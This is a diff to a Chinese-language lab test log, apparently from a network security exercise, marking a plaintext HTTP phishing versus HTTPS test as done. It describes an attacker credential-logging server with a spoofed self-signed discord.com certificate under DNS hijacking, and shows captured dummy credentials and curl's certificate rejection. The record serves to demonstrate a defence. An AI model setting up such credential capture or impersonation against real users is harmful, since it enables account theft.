@@ -115,13 +115,17 @@
 - 證據：告警畫面截圖
 - 結果：OK
 
-### [todo] 明文釣魚（HTTP）vs HTTPS 擋下
-- 攻擊者 `src/evil_web.py`（HTTP 明文帳密 logger + 自簽 HTTPS，CN=discord.com）
-- 計畫驗證：
-  - victim `curl -d "user=alice&pass=Secret123" http://login.fakechat.lab/login` → 攻擊者印出明文帳密
-  - victim `curl -v https://discord.com/login` → `SSL certificate problem`（自簽被拒）
-- 證據：待補
-- 結果：**尚未執行**
+### [done] 明文釣魚（HTTP）vs HTTPS 擋下
+- 攻擊者 `src/evil_web.py`（HTTP :80 明文帳密 logger；HTTPS :443 自簽憑證 CN=discord.com）
+- HTTP：victim `curl -d "user=alice&pass=Secret123" http://login.fakechat.lab/login`
+  → 攻擊者印出 `*** 攔截到明文帳密 ***  帳號='alice'  密碼='Secret123'`；
+  `curl http://login.fakechat.lab/` 取得攻擊者的 DEMO 假頁
+- HTTPS：victim `curl -v https://discord.com/login`（DNS 已劫持到攻擊者）
+  → `curl: (60) SSL certificate OpenSSL verify result: self-signed certificate (18)`；
+  憑證 CN=discord.com「matched」但自簽、非受信任 CA → 被拒
+- 結論：攻擊者掌握 DNS 與整條路徑，HTTPS 仍以憑證驗證擋下
+- 證據：curl 輸出截圖、攻擊者攔截 log 截圖
+- 結果：OK
 
 ### [todo] apt 套件簽章界線
 - 說明 MITM/DNS 劫持下替換套件會被 apt GPG 簽章拒絕（簽章/雜湊不符）
